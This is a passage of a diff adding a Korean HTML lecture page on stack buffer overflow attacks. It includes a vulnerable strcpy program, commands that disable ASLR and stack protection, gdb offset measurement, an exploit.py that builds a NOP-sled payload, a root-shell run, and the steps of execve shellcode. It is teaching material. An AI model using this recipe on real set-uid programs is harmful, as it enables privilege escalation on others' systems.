+   <span class="c-com">/* buffer overflow 발생 */</span>
+   <span class="c-fn">strcpy</span>(buffer, str);
+}
+<span class="c-kw">int</span> <span class="c-fn">main</span>() {
+   <span class="c-kw">char</span> *str = <span class="c-str">"This is definitely longer than 12"</span>;
+   <span class="c-fn">foo</span>(str);
+   <span class="c-kw">return</span> <span class="c-num">1</span>;
+}</code></pre>
+            <p><code class="inline">buffer</code>는 12바이트인데 더 긴 문자열을 복사 → 프레임 포인터·<strong>Return Address</strong>까지 덮어쓴다.</p>
+          </div>
+          <div class="svg-wrap">
+            <svg viewBox="0 0 360 300" xmlns="http://www.w3.org/2000/svg">
+              <defs><marker id="arE" markerWidth="8" markerHeight="8" refX="7" refY="4" orient="auto"><path d="M0,0 L8,4 L0,8 z" fill="#f87171"/></marker></defs>
+              <rect x="90" y="30" width="170" height="30" fill="#1e2a44" stroke="#4a5a7a"/><text x="175" y="50" fill="#e5e9f0" font-size="11" text-anchor="middle">str (pointer)</text>
+              <rect x="90" y="60" width="170" height="30" fill="#2a3b5e" stroke="#f87171" stroke-width="2"/><text x="175" y="80" fill="#fff" font-size="11" text-anchor="middle">Return Address</text>
+              <rect x="90" y="90" width="170" height="30" fill="#1e2a44" stroke="#4a5a7a"/><text x="175" y="110" fill="#e5e9f0" font-size="11" text-anchor="middle">Prev Frame Ptr</text>
+              <rect x="90" y="120" width="170" height="30" fill="#232d44" stroke="#4a5a7a"/><text x="175" y="140" fill="#e5e9f0" font-size="11" text-anchor="middle">buffer[11]</text>
+              <rect x="90" y="150" width="170" height="60" fill="#232d44" stroke="#4a5a7a" stroke-dasharray="3"/><text x="175" y="185" fill="#9aa5b8" font-size="11" text-anchor="middle">⋮</text>
+              <rect x="90" y="210" width="170" height="30" fill="#232d44" stroke="#4a5a7a"/><text x="175" y="230" fill="#e5e9f0" font-size="11" text-anchor="middle">buffer[0]</text>
+              <text x="300" y="245" fill="#9aa5b8" font-size="10" transform="rotate(-90 300 245)">Buffer copy ↑</text>
+              <line x1="282" y1="225" x2="282" y2="55" stroke="#f87171" stroke-width="1.5" marker-end="url(#arE)"/>
+              <text x="30" y="55" fill="#9aa5b8" font-size="10">High</text>
+              <text x="30" y="230" fill="#9aa5b8" font-size="10">Low</text>
+            </svg>
+          </div>
+        </div>
+      </div>
+
+      <div class="card">
+        <h3>What Can We Do? / 공격 흐름 <span class="tag">slide 10–11</span></h3>
+        <div class="split">
+          <div class="desc">
+            <p>버퍼를 넘치게 쓰면서 <strong>Return Address를 공격자가 심은 코드의 주소</strong>로 덮어쓴다. 함수가 <code class="inline">ret</code>하는 순간 EIP가 그 주소로 이동 → 공격자 코드 실행.</p>
+            <h4>badfile로 넘겨지는 내용</h4>
+            <ul>
+              <li>버퍼를 채우는 더미 + <strong>New Address</strong>(RA 위치에 올 값) + 실행시킬 코드</li>
+              <li>RA가 올바른 목표로 교체되면 "Overwrite"된 영역을 거쳐 코드가 실행된다.</li>
+            </ul>
+          </div>
+          <div class="svg-wrap">
+            <svg viewBox="0 0 420 280" xmlns="http://www.w3.org/2000/svg">
+              <defs><marker id="arF" markerWidth="9" markerHeight="9" refX="7" refY="4" orient="auto"><path d="M0,0 L8,4 L0,8 z" fill="#38bdf8"/></marker></defs>
+              <text x="70" y="25" fill="#9aa5b8" font-size="10" text-anchor="middle">Stack before</text>
+              <rect x="20" y="35" width="110" height="40" fill="#1e2a44" stroke="#4a5a7a"/><text x="75" y="60" fill="#e5e9f0" font-size="10" text-anchor="middle">Arguments</text>
+              <rect x="20" y="75" width="110" height="28" fill="#2a3b5e" stroke="#4a5a7a"/><text x="75" y="93" fill="#e5e9f0" font-size="10" text-anchor="middle">Return Addr</text>
+              <rect x="20" y="103" width="110" height="24" fill="#1e2a44" stroke="#4a5a7a"/><text x="75" y="119" fill="#e5e9f0" font-size="9" text-anchor="middle">Prev FP</text>
+              <rect x="20" y="127" width="110" height="80" fill="#232d44" stroke="#4a5a7a"/><text x="75" y="160" fill="#e5e9f0" font-size="10" text-anchor="middle">buffer[99]</text><text x="75" y="195" fill="#e5e9f0" font-size="10" text-anchor="middle">buffer[0]</text>
+              <text x="160" y="125" fill="#fff" font-size="22">+</text>
+              <text x="250" y="25" fill="#9aa5b8" font-size="10" text-anchor="middle">badfile</text>
+              <rect x="195" y="35" width="110" height="38" fill="#2a3b5e" stroke="#38bdf8"/><text x="250" y="58" fill="#fff" font-size="10" text-anchor="middle">Malicious Code</text>
+              <rect x="195" y="73" width="110" height="34" fill="#1e2a44" stroke="#4a5a7a"/>
+              <rect x="195" y="107" width="110" height="28" fill="#2a3b5e" stroke="#38bdf8" stroke-width="2"/><text x="250" y="126" fill="#fff" font-size="10" text-anchor="middle">New Address</text>
+              <rect x="195" y="135" width="110" height="72" fill="#1e2a44" stroke="#4a5a7a"/>
+              <line x1="320" y1="120" x2="350" y2="120" stroke="#38bdf8" stroke-width="1.5" marker-end="url(#arF)"/>
+              <text x="355" y="60" fill="#e5e9f0" font-size="10">New RA가</text>
+              <text x="355" y="76" fill="#e5e9f0" font-size="10">코드를</text>
+              <text x="355" y="92" fill="#e5e9f0" font-size="10">가리킴</text>
+              <path d="M360,112 C395,95 395,55 320,52" fill="none" stroke="#38bdf8" stroke-width="1.5" marker-end="url(#arF)"/>
+            </svg>
+          </div>
+        </div>
+      </div>
+
+      <div class="card">
+        <h3>Consequences of Buffer Overflow <span class="tag">slide 12</span></h3>
+        <p>리턴 주소를 임의 값으로 덮으면 그 주소가 가리키는 대상에 따라 결과가 갈린다.</p>
+        <ul>
+          <li>Invalid instruction — 일반 데이터나 heap을 가리킴</li>
+          <li>Non-existing address — 존재하지 않는 주소</li>
+          <li>Access violation — 커널 영역 등 접근 위반</li>
+          <li><span style="color:var(--red)"><strong>Attacker's code</strong> — 악성 코드를 실행해 시스템 접근 권한 획득</span> (공격의 목표)</li>
+        </ul>
+      </div>
+    </section>
+
+    <!-- 04 -->
+    <section id="s04">
+      <div class="sec-head"><span class="sec-num">04</span><h2>실습 환경 &amp; 취약 프로그램</h2></div>
+      <div class="sec-divider"></div>
+
+      <div class="card">
+        <h3>Experiment Setup — 대응책 끄기 <span class="tag">slide 13</span></h3>
+        <p>공격이 성립하도록, 세 가지 대응책을 꺼서 컴파일한다(교육용 환경).</p>
+<pre><code><span class="c-com"># 1) 메모리 랜덤화(ASLR) 끄기</span>
+$ sudo sysctl -w kernel.randomize_va_space=0
+
+<span class="c-com"># 2) 실행가능 스택 + 스택보호 제거로 컴파일</span>
+$ gcc -m32 <span class="c-hl">-z execstack</span> <span class="c-hl">-fno-stack-protector</span> -o stack stack.c
+
+<span class="c-com"># 3) /bin/sh 대응책 우회: sh를 zsh로 링크</span>
+$ sudo ln -sf /bin/zsh /bin/sh</code></pre>
+        <div class="callout"><code class="inline">head -c 100 /dev/urandom &gt; badfile</code>이면 정상 종료("Returned Properly"), <code class="inline">head -c 160</code>처럼 길면 <strong>Segmentation fault</strong> — RA가 깨져 엉뚱한 곳으로 리턴한 것.</div>
+        <div class="callout warn">이 설정들은 <strong>왜 공격이 막히는지</strong>를 이해하기 위해 일부러 끈 것이다. 실제 시스템에서는 모두 켜져 있으며, 9~13절의 대응책이 이를 다룬다.</div>
+      </div>
+
+      <div class="card">
+        <h3>Vulnerable Program (stack.c) <span class="tag">slide 14–15</span></h3>
+        <div class="split">
+          <div class="desc">
+<pre><code><span class="c-kw">int</span> <span class="c-fn">foo</span>(<span class="c-kw">char</span> *str) {
+   <span class="c-kw">char</span> buffer[<span class="c-num">100</span>];
+   <span class="c-com">/* overflow 지점 */</span>
+   <span class="c-fn">strcpy</span>(buffer, str);
+   <span class="c-kw">return</span> <span class="c-num">1</span>;
+}
+<span class="c-kw">int</span> <span class="c-fn">main</span>(<span class="c-kw">int</span> argc, <span class="c-kw">char</span> **argv) {
+   <span class="c-kw">char</span> str[<span class="c-num">400</span>];
+   FILE *badfile;
+   badfile = <span class="c-fn">fopen</span>(<span class="c-str">"badfile"</span>, <span class="c-str">"r"</span>);
+   <span class="c-fn">fread</span>(str, <span class="c-kw">sizeof</span>(<span class="c-kw">char</span>), <span class="c-num">300</span>, badfile);
+   <span class="c-fn">foo</span>(str);
+   <span class="c-fn">printf</span>(<span class="c-str">"Returned Properly\n"</span>);
+   <span class="c-kw">return</span> <span class="c-num">1</span>;
+}</code></pre>
+          </div>
+          <div class="desc">
+            <ul>
+              <li><code class="inline">badfile</code>에서 300바이트를 읽어 400바이트 <code class="inline">str</code>에 저장</li>
+              <li><code class="inline">str</code>을 인자로 <code class="inline">foo()</code> 호출 → <code class="inline">buffer[100]</code>로 <code class="inline">strcpy</code></li>
+            </ul>
+            <div class="callout warn"><strong>Note:</strong> badfile은 사용자가 만든다 → 내용 전체가 공격자 통제 하에 있다. 그래서 공격이 가능하다.</div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- 05 -->
+    <section id="s05">
+      <div class="sec-head"><span class="sec-num">05</span><h2>Task A — 버퍼와 리턴 주소 사이 거리</h2></div>
+      <div class="sec-divider"></div>
+
+      <div class="card">
+        <h3>Creation of Malicious Input (badfile) — 두 과제 <span class="tag">slide 16</span></h3>
+        <p>공격 입력을 만들려면 두 가지를 알아내야 한다.</p>
+        <div class="tbl-wrap"><table>
+          <thead><tr><th>과제</th><th>내용</th></tr></thead>
+          <tbody>
+            <tr><td><strong>Task A</strong></td><td>버퍼의 시작(base)부터 <strong>리턴 주소까지의 거리(offset)</strong></td></tr>
+            <tr><td><strong>Task B</strong></td><td>실행시킬 코드를 놓을 <strong>주소</strong>(리턴 주소에 써 넣을 값)</td></tr>
+          </tbody>
+        </table></div>
+        <div class="callout key">입력은 <strong>NOP(0x90)</strong>으로 채우고 실행 코드는 버퍼 끝쪽에 둔다. 가운데 특정 위치(Task A)에 리턴 주소를, 그 값은 NOP 구간(Task B)을 가리키게 한다.</div>
+      </div>
+
+      <div class="card">
+        <h3>gdb로 거리 측정 <span class="tag">slide 17</span></h3>
+        <div class="split">
+          <div class="desc">
+<pre><code>$ gcc -m32 -z execstack -fno-stack-protector <span class="c-hl">-g</span> \
+      -o stack_gdb stack.c
+$ touch badfile
+$ gdb stack_gdb
+(gdb) <span class="c-fn">b</span> foo        <span class="c-com">; foo에 중단점</span>
+(gdb) run
+(gdb) next
+(gdb) <span class="c-fn">p</span> $ebp
+$1 = (<span class="c-kw">void</span> *) 0xbffffeaf8
+(gdb) <span class="c-fn">p</span> &amp;buffer
+$2 = (<span class="c-kw">char</span> (*)[100]) 0xbfffea8c
+(gdb) <span class="c-fn">p/d</span> 0xbfffeaf8 - 0xbfffea8c
+$3 = 108</code></pre>
+          </div>
+          <div class="desc">
+            <h4>거리 계산</h4>
+            <ul>
+              <li><code class="inline">ebp - &amp;buffer = 108</code> → 버퍼 시작부터 저장된 ebp까지가 108바이트</li>
+              <li>리턴 주소는 저장된 ebp 바로 <strong>위 4바이트</strong>(<code class="inline">ebp+4</code>)</li>
+            </ul>
+            <div class="callout key"><strong>거리 = 108 + 4 = 112</strong><br>즉 버퍼 시작에서 112바이트 지점이 리턴 주소 필드다.</div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- 06 -->
+    <section id="s06">
+      <div class="sec-head"><span class="sec-num">06</span><h2>Task B — 코드 주소 추정 &amp; NOP sled</h2></div>
+      <div class="sec-divider"></div>
+
+      <div class="card">
+        <h3>Address of Malicious Code — gdb로 인자 주소 확인 <span class="tag">slide 18</span></h3>
+        <div class="split">
+          <div class="desc">
+            <p>ASLR이 꺼져 있으면(<code class="inline">randomize_va_space=0</code>) 함수 인자의 주소가 <strong>실행할 때마다 동일</strong>하다. 작은 샘플 프로그램으로 그 주소를 직접 출력해 확인할 수 있다.</p>
+<pre><code>$ sudo sysctl -w kernel.randomize_va_space=0
+$ ./prog
+ :: a1's address is 0xbffff370
+$ ./prog
+ :: a1's address is 0xbffff370   <span class="c-com">; 동일!</span></code></pre>
+          </div>
+          <div class="desc">
+            <ul>
+              <li>badfile은 취약 함수의 인자로 전달되므로, gdb로 그 인자(버퍼)의 주소를 찾을 수 있다.</li>
+              <li>ASLR이 꺼져 있어 주소가 고정 → 리턴 주소에 써 넣을 값을 미리 계산 가능.</li>
+            </ul>
+          </div>
+        </div>
+      </div>
+
+      <div class="card">
+        <h3>NOP sled — 명중률 높이기 <span class="tag">slide 19</span></h3>
+        <div class="split">
+          <div class="desc">
+            <p>정확한 주소를 한 번에 맞히기는 어렵다. 그래서 badfile을 <strong>NOP(아무 일도 안 하는 명령, 0x90)</strong>으로 채우고 실행 코드를 끝에 둔다.</p>
+            <ul>
+              <li>리턴 주소가 NOP 구간 <strong>어디든</strong> 떨어지면, CPU가 NOP들을 쭉 흘러 지나 코드까지 도달한다("sled" = 썰매).</li>
+              <li>정확히 맞히지 못해도(Inaccurate Guess) 성공 범위가 넓어진다.</li>
+            </ul>
+            <div class="callout key">NOP 없이 코드만 있으면 → 조금만 빗나가도 실패. NOP sled가 있으면 → 넉넉한 착지 구간 확보.</div>
+          </div>
+          <div class="svg-wrap">
+            <svg viewBox="0 0 400 300" xmlns="http://www.w3.org/2000/svg">
+              <defs><marker id="arG" markerWidth="9" markerHeight="9" refX="4" refY="4" orient="auto"><path d="M0,0 L8,4 L0,8 z" fill="#34d399"/></marker></defs>
+              <text x="100" y="22" fill="#9aa5b8" font-size="10" text-anchor="middle">Without NOP</text>
+              <rect x="40" y="30" width="120" height="34" fill="#2a3b5e" stroke="#4a5a7a"/><text x="100" y="52" fill="#e5e9f0" font-size="10" text-anchor="middle">Malicious Code</text>
+              <rect x="40" y="64" width="120" height="44" fill="#1e2a44" stroke="#4a5a7a"/><text x="100" y="90" fill="#9aa5b8" font-size="9" text-anchor="middle">(Overwrite)</text>
+              <rect x="40" y="108" width="120" height="26" fill="#2a3b5e" stroke="#38bdf8"/><text x="100" y="125" fill="#fff" font-size="9" text-anchor="middle">New Return Addr</text>
+              <rect x="40" y="134" width="120" height="70" fill="#1e2a44" stroke="#4a5a7a"/>
+              <path d="M165,118 C185,100 185,55 162,48" fill="none" stroke="#f87171" stroke-width="1.4" marker-end="url(#arG)"/>
+              <text x="175" y="90" fill="#f87171" font-size="9">Failed</text>
+              <text x="300" y="22" fill="#9aa5b8" font-size="10" text-anchor="middle">With NOP</text>
+              <rect x="240" y="30" width="120" height="30" fill="#2a3b5e" stroke="#4a5a7a"/><text x="300" y="50" fill="#e5e9f0" font-size="10" text-anchor="middle">Malicious Code</text>
+              <rect x="240" y="60" width="120" height="20" fill="#26324d" stroke="#4a5a7a"/><text x="300" y="74" fill="#34d399" font-size="9" text-anchor="middle">NOP</text>
+              <rect x="240" y="80" width="120" height="20" fill="#26324d" stroke="#4a5a7a"/><text x="300" y="94" fill="#34d399" font-size="9" text-anchor="middle">NOP</text>
+              <rect x="240" y="100" width="120" height="20" fill="#26324d" stroke="#4a5a7a"/><text x="300" y="114" fill="#34d399" font-size="9" text-anchor="middle">NOP</text>
+              <rect x="240" y="120" width="120" height="24" fill="#2a3b5e" stroke="#38bdf8"/><text x="300" y="137" fill="#fff" font-size="9" text-anchor="middle">New Return Addr</text>
+              <rect x="240" y="144" width="120" height="60" fill="#1e2a44" stroke="#4a5a7a"/>
+              <path d="M365,130 C388,110 388,95 362,90" fill="none" stroke="#34d399" stroke-width="1.4" marker-end="url(#arG)"/>
+              <text x="372" y="118" fill="#34d399" font-size="9">Success</text>
+              <text x="240" y="225" fill="#34d399" font-size="10">0x90 = NOP · 넓은 착지 구간</text>
+            </svg>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- 07 -->
+    <section id="s07">
+      <div class="sec-head"><span class="sec-num">07</span><h2>badfile 구조 &amp; 제작 / 실행</h2></div>
+      <div class="sec-divider"></div>
+
+      <div class="card">
+        <h3>The Structure of badfile <span class="tag">slide 20</span></h3>
+        <div class="split">
+          <div class="desc">
+            <p>거리 112를 기준으로 badfile을 설계한다.</p>
+            <ul>
+              <li>버퍼 시작 주소(예시) <code class="inline">0xffffd2dc</code></li>
+              <li>저장된 ebp 주소 <code class="inline">0xbfffeaf8</code> (= 리턴주소 바로 아래)</li>
+              <li>리턴 주소 필드 = <code class="inline">ebp+4</code> 위치 → 여기(offset 112)에 <strong>RT(새 리턴값)</strong>를 쓴다.</li>
+              <li>RT가 가리킬 값: 그 뒤 NOP 구간의 한 지점 → 코드로 미끄러져 들어감</li>
+            </ul>
+            <div class="callout">입력이 버퍼에 복사되면, RT 바로 뒤 위치의 주소는 대략 <code class="inline">0xbfffeaf8 + 8</code> 부근. 이 부근(NOP 구간)을 리턴값으로 쓰면 된다.</div>
+          </div>
+          <div class="svg-wrap">
+            <svg viewBox="0 0 440 220" xmlns="http://www.w3.org/2000/svg">
+              <defs><marker id="arH" markerWidth="8" markerHeight="8" refX="7" refY="4" orient="auto"><path d="M0,0 L8,4 L0,8 z" fill="#f87171"/></marker></defs>
+              <line x1="40" y1="60" x2="420" y2="60" stroke="#4a5a7a"/><line x1="40" y1="110" x2="420" y2="110" stroke="#4a5a7a"/>
+              <line x1="40" y1="60" x2="40" y2="110" stroke="#4a5a7a"/><line x1="420" y1="60" x2="420" y2="110" stroke="#4a5a7a"/>
+              <line x1="95" y1="60" x2="95" y2="110" stroke="#4a5a7a"/><text x="67" y="90" fill="#34d399" font-size="11" text-anchor="middle">NOP</text>
+              <line x1="150" y1="60" x2="150" y2="110" stroke="#4a5a7a"/><text x="122" y="90" fill="#34d399" font-size="11" text-anchor="middle">NOP</text>
+              <text x="185" y="90" fill="#9aa5b8" font-size="11" text-anchor="middle">····</text>
+              <line x1="215" y1="60" x2="215" y2="110" stroke="#4a5a7a"/>
+              <rect x="215" y="60" width="55" height="50" fill="#2a3b5e" stroke="#f87171" stroke-width="2"/><text x="242" y="90" fill="#fff" font-size="12" text-anchor="middle">RT</text>
+              <line x1="300" y1="60" x2="300" y2="110" stroke="#4a5a7a"/><text x="285" y="90" fill="#34d399" font-size="11" text-anchor="middle">NOP</text>
+              <text x="320" y="90" fill="#9aa5b8" font-size="11" text-anchor="middle">··</text>
+              <line x1="340" y1="60" x2="340" y2="110" stroke="#4a5a7a"/><text x="325" y="90" fill="#34d399" font-size="10" text-anchor="middle">NOP</text>
+              <rect x="340" y="60" width="80" height="50" fill="#232d44" stroke="#38bdf8"/><text x="380" y="88" fill="#e5e9f0" font-size="9" text-anchor="middle">실행 코드</text>
+              <text x="67" y="128" fill="#9aa5b8" font-size="9" text-anchor="middle">Start of buffer</text>
+              <path d="M242,60 C242,40 300,40 300,58" fill="none" stroke="#f87171" stroke-width="1.3" stroke-dasharray="3" marker-end="url(#arH)"/>
+              <text x="242" y="135" fill="#f87171" font-size="9" text-anchor="middle">RA 필드 (offset 112)</text>
+              <text x="380" y="128" fill="#38bdf8" font-size="9" text-anchor="middle">entry point</text>
+              <text x="135" y="45" fill="#e5e9f0" font-size="10">Distance = 112</text>
+            </svg>
+          </div>
+        </div>
+      </div>
+
+      <div class="card">
+        <h3>Badfile Construction (exploit.py) <span class="tag">slide 21</span></h3>
+        <div class="split">
+          <div class="desc">
+<pre><code><span class="c-com"># ① NOP(0x90)으로 채우기</span>
+content = <span class="c-fn">bytearray</span>(<span class="c-num">0x90</span> <span class="c-kw">for</span> i <span class="c-kw">in</span> <span class="c-fn">range</span>(<span class="c-num">300</span>))
+
+<span class="c-com"># ② 실행 코드를 끝에 배치</span>
+start = <span class="c-num">300</span> - <span class="c-fn">len</span>(shellcode)
+content[start:] = shellcode
+
+<span class="c-com"># ③ offset 112에 리턴 주소 값</span>
+ret = <span class="c-num">0xbfffeaf8</span> + <span class="c-num">112</span>
+content[<span class="c-num">112</span>:<span class="c-num">116</span>] = (ret).<span class="c-fn">to_bytes</span>(<span class="c-num">4</span>, byteorder=<span class="c-str">'little'</span>)
+
+<span class="c-com"># ④ 파일로 저장</span>
+<span class="c-kw">with</span> <span class="c-fn">open</span>(<span class="c-str">'badfile'</span>, <span class="c-str">'wb'</span>) <span class="c-kw">as</span> f:
+    f.<span class="c-fn">write</span>(content)</code></pre>
+          </div>
+          <div class="desc">
+            <h4>offset 지도 (오른쪽 그림)</h4>
+            <ul>
+              <li><code class="inline">0</code> ~ : Buffer[0] (<code class="inline">0xbfffea8c</code>)</li>
+              <li><code class="inline">108</code> : Saved EBP (<code class="inline">0xbfffeaf8</code>)</li>
+              <li><code class="inline">112</code> : RET 필드 (<code class="inline">0xbfffeafc</code>)</li>
+              <li><code class="inline">228</code> : NOP → shellcode 시작</li>
+            </ul>
+            <div class="callout"><code class="inline">0xbfffeaf8 + 120</code>(끝이 0이 아닌 값)을 코드/NOP 시작 주소로 쓰면, 버퍼 시작 기준 offset = 108+120 = <strong>228</strong>. 즉 실행 코드 크기는 <strong>72바이트</strong>까지 가능.</div>
+          </div>
+        </div>
+      </div>
+
+      <div class="card">
+        <h3>리턴 주소에 0이 들어가면 안 되는 이유 <span class="tag">slide 22</span></h3>
+        <p>리턴 주소로 쓸 값 <code class="inline">[0xbfffeaf8 + nnn]</code>의 <strong>어느 바이트에도 0x00이 있으면 안 된다.</strong> badfile에 0이 섞이면 <code class="inline">strcpy()</code>가 거기서 복사를 멈춰 페이로드가 잘린다.</p>
+        <div class="tbl-wrap"><table>
+          <thead><tr><th>계산</th><th>결과</th><th>판정</th></tr></thead>
+          <tbody>
+            <tr><td class="mono">0xbfffeaf8 + 0x78 (=120)</td><td class="mono">0xbfffeb70</td><td style="color:var(--green)">OK — 끝 바이트 0x70 ≠ 0</td></tr>
+            <tr><td class="mono">0xbfffeaf8 + 0x08</td><td class="mono">0xbfffeb00</td><td style="color:var(--red)">✗ 끝 바이트 0x00 → 복사 중단</td></tr>
+          </tbody>
+        </table></div>
+      </div>
+
+      <div class="card">
+        <h3>Execution Results <span class="tag">slide 23</span></h3>
+        <p>대응책을 모두 끈 채 컴파일하고, exploit과 취약 프로그램을 실행하면 권한 상승이 일어난다(교육용 재현).</p>
+<pre><code>$ gcc -o stack -z execstack -fno-stack-protector stack.c
+$ sudo chown root stack
+$ sudo chmod 4755 stack      <span class="c-com"># set-uid root</span>
+
+$ chmod u+x exploit.py
+$ rm badfile
+$ exploit.py                 <span class="c-com"># badfile 생성</span>
+$ ./stack
+# id                         <span class="c-com">← root 셸</span>
+uid=1000(seed) gid=1000(seed) <span class="c-hl">euid=0(root)</span> groups=0(root), ...</code></pre>
+        <div class="callout key"><strong>왜 root가 되나:</strong> <code class="inline">stack</code>이 set-uid root이므로 euid=0으로 실행된다. 그 프로세스 안에서 셸이 뜨면 root 권한 셸이 된다.</div>
+      </div>
+
+      <div class="card">
+        <h3>A Note on Countermeasure (/bin/sh) <span class="tag">slide 24</span></h3>
+        <ul>
+          <li>Ubuntu 16.04에서 <code class="inline">/bin/sh → /bin/dash</code>, dash에는 <strong>대응책</strong>이 있다.</li>
+          <li>set-uid 프로세스 안에서 실행되면 <strong>권한을 떨어뜨린다</strong>(drop privilege).</li>
+          <li>우회 1 — <code class="inline">/bin/sh</code>를 다른 셸로 링크(실습 단순화): <code class="inline">sudo ln -sf /bin/zsh /bin/sh</code></li>
+          <li>우회 2 — 셸코드를 바꿔 대응책 무력화 (→ 11절, setuid(0) 삽입)</li>
+        </ul>
+      </div>
+    </section>
+
+    <!-- 08 -->
+    <section id="s08">
+      <div class="sec-head"><span class="sec-num">08</span><h2>Shellcode 구성 원리</h2></div>
+      <div class="sec-divider"></div>
+
+      <div class="card">
+        <h3>Shellcode란 &amp; 목표 <span class="tag">slide 25–26</span></h3>
+        <div class="split">
+          <div class="desc">
+            <p>악성 코드의 목적은 <strong>셸을 띄워 더 많은 명령을 실행(시스템 접근)</strong>하는 것. C로 쓰면 다음과 같다.</p>
+<pre><code><span class="c-kw">char</span> *name[<span class="c-num">2</span>];
+name[<span class="c-num">0</span>] = <span class="c-str">"/bin/sh"</span>;
+name[<span class="c-num">1</span>] = NULL;
+<span class="c-fn">execve</span>(name[<span class="c-num">0</span>], name, NULL);</code></pre>
+            <h4>Challenges</h4>
+            <ul>
+              <li><strong>Loader Issue</strong> — 보통의 바이너리처럼 로더가 올려주지 않음</li>
+              <li><strong>Zeros in the code</strong> — 코드에 0x00이 있으면 strcpy에서 잘림</li>
+            </ul>
+          </div>
+          <div class="desc">
+            <h4>execve 호출에 쓰이는 레지스터</h4>
+            <div class="tbl-wrap"><table>
+              <thead><tr><th>레지스터</th><th>의미</th></tr></thead>
+              <tbody>
+                <tr><td class="mono">eax</td><td>0x0b(11) = execve() 시스템콜 번호</td></tr>
+                <tr><td class="mono">ebx</td><td>"/bin/sh" 문자열 주소</td></tr>
+                <tr><td class="mono">ecx</td><td>인자 배열 주소 (argv[0]=/bin/sh, argv[1]=0)</td></tr>
+                <tr><td class="mono">edx</td><td>0 (환경변수 없음)</td></tr>
+                <tr><td class="mono">int 0x80</td><td>시스템 콜 호출</td></tr>
+              </tbody>
+            </table></div>
+          </div>
+        </div>
+      </div>
+
+      <div class="card">
+        <h3>x86-32 레지스터 &amp; Byte Ordering <span class="tag">slide 27–28</span></h3>
+        <div class="split">
+          <div class="desc">
+            <h4>레지스터 폭</h4>
+            <ul>
+              <li><code class="inline">eax</code> = 32bit, <code class="inline">ax</code> = 16bit</li>
+              <li><code class="inline">ax = ah + al</code> (상위 8 + 하위 8)</li>
+              <li><code class="inline">ah</code>=8bit, <code class="inline">al</code>=8bit</li>
+            </ul>
+            <div class="callout key"><code class="inline">al</code>(1바이트)만 다루면, 레지스터 전체를 0으로 비운 뒤 하위 1바이트에만 값을 넣어 <strong>상위 바이트의 0x00을 코드에 노출하지 않을 수</strong> 있다.</div>
+          </div>
+          <div class="desc">
+            <h4>Little-endian 저장</h4>
+            <p>x86은 <strong>리틀 엔디언</strong> — 낮은 주소에 최하위 바이트가 온다.</p>
+<pre><code>값: 0x01234567
+Big Endian    : 01 23 45 67
+Little Endian : 67 45 23 01</code></pre>
+            <p>"/bin//sh" (8바이트, 정렬용 <code class="inline">/</code> 하나 추가):</p>
+<pre><code>/bin → 0x6E 69 62 2F
+//sh → 0x68 73 2F 2F</code></pre>
+          </div>
+        </div>
+      </div>
+
+      <div class="card">
+        <h3>어셈블리 셸코드의 구조(개념) <span class="tag">slide 29–30</span></h3>
+        <p class="lead">강의의 셸코드는 다음 <strong>논리 흐름</strong>을 어셈블리로 구현한 것이다. (아래는 각 단계가 <em>무엇을 하는지</em>에 대한 개념 설명)</p>
+        <div class="tbl-wrap"><table>
+          <thead><tr><th>단계</th><th>명령(개념)</th><th>목적</th></tr></thead>
+          <tbody>
+            <tr><td>1</td><td class="asm">xor eax, eax</td><td>eax를 0으로 (코드에 0x00 없이 0 만들기)</td></tr>
+            <tr><td>2</td><td class="asm">push eax</td><td>문자열 끝의 NULL 종료를 스택에 놓음</td></tr>
+            <tr><td>3</td><td class="asm">push "/bin//sh" 조각</td><td>"/bin//sh" 문자열을 스택에 구성</td></tr>
+            <tr><td>4</td><td class="asm">mov ebx, esp</td><td>ebx ← 문자열 주소</td></tr>
+            <tr><td>5</td><td class="asm">push eax; push ebx; mov ecx, esp</td><td>argv 배열 구성, ecx ← argv 주소</td></tr>
+            <tr><td>6</td><td class="asm">cdq</td><td>edx ← 0 (환경변수 없음)</td></tr>
+            <tr><td>7</td><td class="asm">mov al, 0x0b</td><td>eax 하위바이트에 execve 번호 11</td></tr>
+            <tr><td>8</td><td class="asm">int 0x80</td><td>execve 시스템콜 호출</td></tr>
+          </tbody>
+        </table></div>
+        <div class="callout key"><strong>Zero 제거 핵심:</strong> 0을 상수로 직접 쓰는 대신 <code class="inline">xor reg,reg</code>로 만들고, 작은 값은 <code class="inline">al</code>(1바이트 operand)에만 넣는다. 그래야 기계어에 0x00이 들어가지 않아 strcpy에서 잘리지 않는다.</div>
+        <div class="split" style="margin-top:14px">
+          <div class="desc">
+            <h4>레지스터 세팅 흐름 (slide 30)</h4>
+            <ul>
+              <li>(a) 문자열 "/bin//sh"를 스택에 쌓고 <code class="inline">ebx</code>가 그 시작을 가리킴</li>
+              <li>(b) argv 포인터 배열을 쌓아 <code class="inline">ecx</code>가 가리키게, <code class="inline">eax=11</code>, <code class="inline">edx=0</code></li>
+            </ul>
+          </div>
+          <div class="svg-wrap">
+            <svg viewBox="0 0 360 240" xmlns="http://www.w3.org/2000/svg">
+              <defs><marker id="arI" markerWidth="8" markerHeight="8" refX="7" refY="4" orient="auto"><path d="M0,0 L8,4 L0,8 z" fill="#38bdf8"/></marker></defs>
+              <rect x="110" y="20" width="110" height="26" fill="#2a3b5e" stroke="#4a5a7a"/><text x="165" y="38" fill="#e5e9f0" font-size="10" text-anchor="middle">NOP / Code</text>
+              <rect x="110" y="46" width="110" height="24" fill="#1e2a44" stroke="#4a5a7a"/><text x="165" y="63" fill="#e5e9f0" font-size="10" text-anchor="middle">0</text>
+              <rect x="110" y="70" width="110" height="24" fill="#1e2a44" stroke="#4a5a7a"/><text x="165" y="87" fill="#e5e9f0" font-size="10" text-anchor="middle">//sh</text>
+              <rect x="110" y="94" width="110" height="24" fill="#1e2a44" stroke="#4a5a7a"/><text x="165" y="111" fill="#e5e9f0" font-size="10" text-anchor="middle">/bin</text>
+              <rect x="110" y="118" width="110" height="24" fill="#1e2a44" stroke="#4a5a7a"/><text x="165" y="135" fill="#e5e9f0" font-size="10" text-anchor="middle">0</text>
+              <rect x="110" y="142" width="110" height="24" fill="#1e2a44" stroke="#4a5a7a"/><text x="165" y="159" fill="#e5e9f0" font-size="10" text-anchor="middle">argv ptr</text>
+              <text x="40" y="112" fill="#9aa5b8" font-size="10">esp→</text>
+              <line x1="230" y1="106" x2="300" y2="106" stroke="#38bdf8" stroke-width="1.3" marker-end="url(#arI)"/>
